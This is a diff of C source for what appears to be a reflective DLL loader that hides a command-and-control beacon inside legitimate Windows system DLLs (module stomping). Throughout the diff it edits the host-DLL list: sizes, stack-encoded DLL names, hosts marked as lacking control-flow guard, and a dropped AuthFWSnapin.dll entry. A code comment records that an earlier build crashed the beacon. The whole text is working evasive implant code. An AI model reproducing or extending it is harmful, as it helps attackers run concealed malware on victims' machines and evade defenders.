@@ -65,7 +65,7 @@ typedef unsigned long long BW_PTR;                  /* pointer-sized unsigned */
 #define BW_OPT_MAGIC        IMAGE_NT_OPTIONAL_HDR64_MAGIC
 #elif defined(_M_IX86)
 typedef unsigned long BW_PTR;
-#define BW_HOSTS            6
+#define BW_HOSTS            5
 #define BW_PEB()            ((BW_PTR)__readfsdword(0x30))
 #define BW_PEB_LDR          0x0C
 #define BW_LDR_INLOAD       0x0C
@@ -321,8 +321,7 @@ static __forceinline DWORD bw_host_size(int k) {
     if (k == 1) return 0x08B000;      /* ir50_qcoriginal.dll */
     if (k == 2) return 0x09E000;      /* msrepl40.dll */
     if (k == 3) return 0x0A1000;      /* mswstr10.dll */
-    if (k == 4) return 0x11C000;      /* shellstyle.dll */
-    return 0x4E6000;                  /* AuthFWSnapin.dll */
+    return 0x11C000;                  /* shellstyle.dll */
 #endif
 }
 
@@ -667,7 +666,9 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * (2026-12-06) had a 32-bit file in the x64 list, picked without the
      * machine test: it mapped, the beacon died at once, and the candidate
      * checks below now ask for the machine and for every page of the span
-     * committed. */
+     * committed. The same round showed AuthFWSnapin.dll (in the x86 list
+     * from the start) has a hole at +0x1000 too: it was never reached
+     * while the first fit was taken, and it is out of the list now. */
     {
         DWORD seed = nth->FileHeader.PointerToSymbolTable;
         DWORD first = 0;
@@ -723,13 +724,9 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             } else if (k == 3) { /* mswstr10.dll         0x0a1000, nocfg */
                 wq[0] = 0x007300770073006DULL; wq[1] = 0x0030003100720074ULL;
                 wq[2] = 0x006C006C0064002EULL; wq[3] = 0x0000000000000000ULL;
-            } else if (k == 4) { /* shellstyle.dll       0x11c000, nocfg */
+            } else {             /* shellstyle.dll       0x11c000, nocfg */
                 wq[0] = 0x006C006500680073ULL; wq[1] = 0x007900740073006CULL;
                 wq[2] = 0x0064002E0065006CULL; wq[3] = 0x00000000006C006CULL;
-            } else {             /* AuthFWSnapin.dll     0x4e6000, nocfg */
-                wq[0] = 0x0068007400750041ULL; wq[1] = 0x006E005300570046ULL;
-                wq[2] = 0x006E006900700061ULL; wq[3] = 0x006C006C0064002EULL;
-                wq[4] = 0x0000000000000000ULL;
             }
 #endif
             wname[23] = 0;
